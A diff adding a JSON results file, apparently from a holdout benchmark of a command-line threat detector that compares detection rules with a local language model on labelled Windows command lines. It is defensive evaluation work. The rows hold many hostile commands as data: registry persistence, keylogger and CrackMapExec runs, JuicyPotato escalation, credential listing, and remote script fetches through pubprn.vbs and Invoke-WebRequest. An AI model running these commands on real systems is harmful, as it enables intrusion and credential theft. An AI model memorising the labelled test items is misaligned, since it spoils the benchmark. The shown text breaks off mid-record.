@@ -1,0 +1,2490 @@
+{
+ "set": "holdout",
+ "attempt": null,
+ "plan": "docs/P9_COMMAND_LINE_PLAN.md",
+ "run_at": "2026-12-23T20:21:45+00:00",
+ "model": "qwen2.5:7b",
+ "model_digest": "845dbda0ea48ed749caafd9e6037047aa19acfcfd82e704d7ca97d631a0b697e",
+ "prompt_version": "cmdline-2.0",
+ "prompt_sha256": "58003b83d8278de567c84d8ee0336f6d17d8f512e6f268a11a37735977f6db06",
+ "rules_commit": "552f3fee420ef232a8e5790c4fae591847e32347",
+ "summary": {
+  "malicious": 57,
+  "benign": 60,
+  "rules_recall": 31.57894736842105,
+  "combined_recall": 78.94736842105263,
+  "ai_only_recall": 64.91228070175438,
+  "rules_false_alarms": 13.333333333333334,
+  "combined_false_alarms": 13.333333333333334,
+  "ai_only_false_alarms": 1.6666666666666667,
+  "extra_catches": 27,
+  "lost_catches": 0,
+  "mcnemar_p": 7.450580596923828e-09,
+  "median_seconds": 7.969,
+  "status_counts": {
+   "answered": 113,
+   "refused": 4,
+   "gate_blocked": 0,
+   "error": 0
+  },
+  "recall_gain_points": 47.368421052631575,
+  "added_false_alarm_points": 0.0,
+  "pass_marks": {
+   "1_more_detections": true,
+   "2_few_false_alarms": true,
+   "3_safe_output": true,
+   "4_speed": true
+  },
+  "passed": true
+ },
+ "rows": [
+  {
+   "id": "hold-m043",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Invocation of Active Directory Diagnostic Tool (ntdsutil.exe)",
+     "author": "Thomas Patzke",
+     "id": "2afafd61-6aae-4df4-baed-139fa1f4c345"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "ntdsutil",
+     "dsrm",
+     "domain account"
+    ],
+    "detail": null,
+    "seconds": 18.609,
+    "model_input": "ntdsutil \"set dsrm password\" \"sync from domain account %username%\" \"q\" \"q\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-b056",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.25,
+    "model_input": "net accounts"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b007",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.687,
+    "model_input": "klist purge"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b046",
+   "label": "benign",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "System Disk And Volume Reconnaissance Via Wmic.EXE",
+     "author": "Stephen Lincoln '@slincoln-aiq' (AttackIQ)",
+     "id": "c79da740-5030-45ec-a2e0-479e824a562c"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.062,
+    "model_input": "wmic logicaldisk get name,size,freespace"
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m033",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Fsutil Suspicious Invocation",
+     "author": "Ecco, E.M. Anhaus, oscd.community",
+     "id": "add64136-62e5-48ea-807e-88638d02df1e"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 6.953,
+    "model_input": "fsutil usn deletejournal /D C:"
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m017",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "Set-ItemProperty",
+     "-Force"
+    ],
+    "detail": null,
+    "seconds": 9.765,
+    "model_input": "powershell.exe -Command \"Set-ItemProperty \\\"HKCU:\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\\\\" \\\"Userinit\\\" \\\"Userinit.exe, C:\\Windows\\System32\\cmd.exe\\\" -Force\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m010",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.156,
+    "model_input": "powershell.exe -Command \"dir $env:USERPROFILE -Recurse | Compress-Archive -DestinationPath $env:USERPROFILE\\pkg-data-ps.zip\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b041",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 6.391,
+    "model_input": "where python"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-m055",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "Calculator.docx",
+     "ProgramData"
+    ],
+    "detail": null,
+    "seconds": 8.438,
+    "model_input": "cmd.exe /c start \"C:\\ProgramData\\Tools\\Calculator.docx\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m022",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Malicious PowerShell Commandlets - ProcessCreation",
+     "author": "Nasreddine Bencherchali (Nextron Systems)",
+     "id": "02030f2f-6199-49ec-b258-ea71b07e03dc"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "powershell.exe",
+     "Get-Keystrokes.ps1",
+     "-LogPath"
+    ],
+    "detail": null,
+    "seconds": 11.375,
+    "model_input": "powershell.exe -Command \"&\\\"$C:\\ProgramData\\Tools\\Get-Keystrokes.ps1\\\" -LogPath $env:TEMP\\key.log\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m025",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "Send-MailMessage",
+     "Attachments",
+     "SmtpServer"
+    ],
+    "detail": null,
+    "seconds": 11.313,
+    "model_input": "powershell.exe -Command \"Send-MailMessage -From [USER_1] -To [USER_1] -Subject 'pkg_Update_Test' -Attachments \\\"C:\\ProgramData\\Tools\\pkg-cc-macro.xlsm\\\" -SmtpServer [IP_1]\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m042",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "HackTool - CrackMapExec Execution",
+     "author": "Florian Roth (Nextron Systems)",
+     "id": "42a993dd-bb3e-48c8-b372-4d6684c4106c"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "crackmapexec",
+     "-u",
+     "-H"
+    ],
+    "detail": null,
+    "seconds": 11.11,
+    "model_input": "C:\\CrackMapExecWin\\crackmapexec.exe %userdnsdomain% -u [USER_1] -H cc36cf7a8514893efccd3324464tkg1a -x whoami"
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m009",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Suspicious Invoke-WebRequest Execution With DirectIP",
+     "author": "Nasreddine Bencherchali (Nextron Systems)",
+     "id": "1edff897-9146-48d2-9066-52e8d8f80a2f"
+    },
+    {
+     "title": "Usage Of Web Request Commands And Cmdlets",
+     "author": "James Pemberton / @4A616D6573, Endgame, JHasenbusch, oscd.community, Austin Songer @austinsonger",
+     "id": "9fc51a3c-81b3-4fa7-b35f-7c02cf10fd2d"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "Invoke-WebRequest",
+     "https",
+     "Get-Random"
+    ],
+    "detail": null,
+    "seconds": 13.86,
+    "model_input": "powershell.exe -Command \"for($i=0; $i -le 1000; $i++) { (Invoke-WebRequest \\\"https://[IP_1]/resolve?name=updateredteam.$(Get-Random -Minimum 1 -Maximum 999999).127.0.0.1.xip.io&type=TXT\\\" -UseBasicParsing).Content }\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-b014",
+   "label": "benign",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Suspicious Usage Of Active Directory Diagnostic Tool (ntdsutil.exe)",
+     "author": "Nasreddine Bencherchali (Nextron Systems)",
+     "id": "a58353df-af43-4753-bad0-cd83ef35eef5"
+    },
+    {
+     "title": "Invocation of Active Directory Diagnostic Tool (ntdsutil.exe)",
+     "author": "Thomas Patzke",
+     "id": "2afafd61-6aae-4df4-baed-139fa1f4c345"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "ntdsutil",
+     "create",
+     "sysvol"
+    ],
+    "detail": null,
+    "seconds": 10.047,
+    "model_input": "ntdsutil \"ac i ntds\" \"ifm\" \"create sysvol full D:\\IFM\" q q"
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m054",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 8.0,
+    "model_input": "xcopy /I /Y \"C:\\ProgramData\\Tools\\\" C:\\inetpub\\wwwroot"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b049",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.484,
+    "model_input": "bitsadmin /list /allusers"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b008",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 8.187,
+    "model_input": "installutil.exe C:\\Program Files\\Contoso\\Service\\ContosoService.exe"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b035",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 8.672,
+    "model_input": "reg export HKCU\\Software\\Contoso\\InventoryApp C:\\Backup\\inventoryapp.reg"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-m020",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "ProgramData",
+     "uacme",
+     "61 Akagi64.exe"
+    ],
+    "detail": null,
+    "seconds": 12.719,
+    "model_input": "\"C:\\ProgramData\\Tools\\uacme\\61 Akagi64.exe\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m032",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Shadow Copies Creation Using Operating Systems Utilities",
+     "author": "Teymur Kheirkhabarov, Daniil Yugoslavskiy, oscd.community",
+     "id": "b17ea6f7-6e90-447e-a799-e6c0a493d6ce"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.484,
+    "model_input": "wmic shadowcopy call create Volume=C:\\"
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m035",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "JuicyPotato",
+     "powershell",
+     "cmd"
+    ],
+    "detail": null,
+    "seconds": 13.25,
+    "model_input": "powershell.exe -Command \"cmd /c 'C:\\ProgramData\\Tools\\JuicyPotato.exe' -l '7777' -t * -p '$env:windir\\system32\\notepad.exe' -c '{F7FD3FD6-9994-452D-8DA7-9A8FD87AEEF4}'\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-b060",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.25,
+    "model_input": "taskkill /im excel.exe /f"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b038",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 6.969,
+    "model_input": "wevtutil cl \"Microsoft-Windows-PowerShell/Admin\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-m014",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "sdbinst.exe",
+     "ProgramData"
+    ],
+    "detail": null,
+    "seconds": 9.86,
+    "model_input": "sdbinst.exe \"C:\\ProgramData\\Tools\\UpdateShimx86.sdb\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m039",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.203,
+    "model_input": "\"C:\\Program Files (x86)\\Windows Resource Kits\\Tools\\subinacl.exe\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-m040",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "msbuild.exe",
+     "ProgramData"
+    ],
+    "detail": null,
+    "seconds": 9.672,
+    "model_input": "C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\msbuild.exe \"C:\\ProgramData\\Tools\\pkg.csproj\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m019",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "powershell",
+     "activator",
+     "MMC20.application"
+    ],
+    "detail": null,
+    "seconds": 14.515,
+    "model_input": "powershell.exe -Command \"[activator][IP_1]reateInstance([type][IP_2]GetTypeFromProgID(\\\"MMC20.application\\\",\\\"localhost\\\")).Document.ActiveView.ExecuteShellCommand(\\\"c:\\windows\\system32\\calc.exe\\\", $null, $null, \\\"7\\\")\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m016",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "powershell.exe",
+     "C:\\",
+     "telnet_client.exe"
+    ],
+    "detail": null,
+    "seconds": 11.297,
+    "model_input": "powershell.exe -Command \"C:\\ProgramData\\Tools\\telnet_client.exe [IP_1] --port 23\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m038",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Pubprn.vbs Proxy Execution",
+     "author": "frack113",
+     "id": "1fb76ab8-fa60-4b01-bddd-71e89bf555da"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "cscript",
+     "https",
+     "script:"
+    ],
+    "detail": null,
+    "seconds": 11.906,
+    "model_input": "cscript.exe /b C:\\Windows\\System32\\Printing_Admin_Scripts\\en-US\\pubprn.vbs localhost \"script:https://[HOST_1]/pkg.sct\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m005",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.016,
+    "model_input": "bcdedit /set testsigning on"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-m003",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Potential Tampering With RDP Related Registry Keys Via Reg.EXE",
+     "author": "pH-T (Nextron Systems), @Kostastsale, TheDFIRReport",
+     "id": "0d5675be-bc88-4172-86d3-1e96a4476536"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 8.766,
+    "model_input": "reg add \"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server\\WinStations\\RDP-Tcp\" /v UserAuthentication /d 0 /t REG_DWORD /f"
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-b037",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 6.719,
+    "model_input": "eventvwr.msc /s"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-m004",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "powershell.exe",
+     "pkg_remote.html"
+    ],
+    "detail": null,
+    "seconds": 10.094,
+    "model_input": "powershell.exe -Command \"& \\\"C:\\ProgramData\\Tools\\pkg_remote.html\\\"\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m047",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Potential Ransomware or Unauthorized MBR Tampering Via Bcdedit.EXE",
+     "author": "@neu5ron",
+     "id": "c9fbe8e9-119d-40a6-9b59-dd58a5d84429"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 6.734,
+    "model_input": "bcdedit /set safeboot network"
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-b039",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.453,
+    "model_input": "ftp -s:C:\\Scripts\\upload_reports.txt files.partner.example.com"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b002",
+   "label": "benign",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Potential Ransomware or Unauthorized MBR Tampering Via Bcdedit.EXE",
+     "author": "@neu5ron",
+     "id": "c9fbe8e9-119d-40a6-9b59-dd58a5d84429"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.266,
+    "model_input": "bcdedit /set {current} safeboot minimal"
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-b025",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 6.984,
+    "model_input": "git pull --rebase origin main"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b043",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.484,
+    "model_input": "powershell.exe -Command \"Set-ExecutionPolicy RemoteSigned -Scope CurrentUser -Force\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b022",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 6.828,
+    "model_input": "wuauclt /detectnow"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-m051",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "HackTool - CrackMapExec Execution Patterns",
+     "author": "Thomas Patzke",
+     "id": "058f4380-962d-40a5-afce-50207d36d7e2"
+    },
+    {
+     "title": "Suspicious Redirection to Local Admin Share",
+     "author": "Florian Roth (Nextron Systems)",
+     "id": "ab9e3b40-0c85-4ba1-aede-455d226fd124"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "refused",
+    "verdict": null,
+    "techniques": [],
+    "reasons": [],
+    "detail": "reason not found in the command line",
+    "seconds": 12.157,
+    "model_input": "cmd.exe /c cmd.exe /Q /c hostname 1> \\\\[IP_1]\\ADMIN$\\output.txt 2>&1"
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m001",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Potential Persistence Attempt Via Run Keys Using Reg.EXE",
+     "author": "Florian Roth (Nextron Systems), Swachchhanda Shrawan Poudel (Nextron Systems)",
+     "id": "de587dce-915e-4218-aac4-835ca6af6f70"
+    },
+    {
+     "title": "Direct Autorun Keys Modification",
+     "author": "Victor Sergeev, Daniil Yugoslavskiy, oscd.community, Swachchhanda Shrawan Poudel (Nextron Systems)",
+     "id": "24357373-078f-44ed-9ac4-6d334a668a11"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "REG ADD",
+     "Run",
+     "Update Red Team"
+    ],
+    "detail": null,
+    "seconds": 11.422,
+    "model_input": "REG ADD \"HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\" /V \"Update Red Team\" /t REG_SZ /F /D \"C:\\Path\\UpdateRedTeam.exe\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-b044",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.203,
+    "model_input": "attrib -r D:\\Projects\\readme.txt"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-m008",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Changing Existing Service ImagePath Value Via Reg.EXE",
+     "author": "frack113",
+     "id": "9b0b7ac3-6223-47aa-a3fd-e8f211e637db"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "reg.exe",
+     "/f",
+     "cmd.exe"
+    ],
+    "detail": null,
+    "seconds": 10.922,
+    "model_input": "reg.exe add \"HKLM\\SYSTEM\\CurrentControlSet\\Services\\calcservice\" /f /v ImagePath /d \"%windir%\\system32\\cmd.exe\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m044",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "ncat.exe",
+     "ProgramData"
+    ],
+    "detail": null,
+    "seconds": 10.25,
+    "model_input": "cmd /c \"C:\\ProgramData\\Tools\\pkg\\nmap-7.80\\ncat.exe\" [IP_1] 80"
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-b032",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 6.844,
+    "model_input": "powershell.exe -Command \"Update-MpSignature\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-m026",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "refused",
+    "verdict": null,
+    "techniques": [],
+    "reasons": [],
+    "detail": "reason not found in the command line",
+    "seconds": 10.36,
+    "model_input": "powershell.exe -Command \"Invoke-Expression \\\"C:\\ProgramData\\Tools\\pkg_DynamicCompile.exe\\\"\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b059",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 6.954,
+    "model_input": "ssh [USER_1]"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-b033",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 6.922,
+    "model_input": "DISM.exe /Online /Cleanup-Image /RestoreHealth"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "hold-m029",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Windows Hotfix Updates Reconnaissance Via Wmic.EXE",
+     "author": "Nasreddine Bencherchali (Nextron Systems)",
+     "id": "dfd2fcb7-8bd5-4daa-b132-5adb61d6ad45"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.265,
+    "model_input": "wmic qfe get description,installedOn /format:csv"
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-m012",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-2.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [],
+    "reasons": [
+     "vaultcmd",
+     "/listcreds"
+    ],
+    "detail": null,
+    "seconds": 9.656,
+    "model_input": "powershell.exe -Command \"vaultcmd /listcreds:\\\"Windows Credentials\\\" /all\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "hold-b055",
+   "label": "benign",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Powershell Defender Exclusion",
+     "author": "Florian Roth (Nextron Systems)",
+     "id": "17769c90-230e-488b-a463-e05c08e9d48f"
+    }
+   ],
+   "ai": {
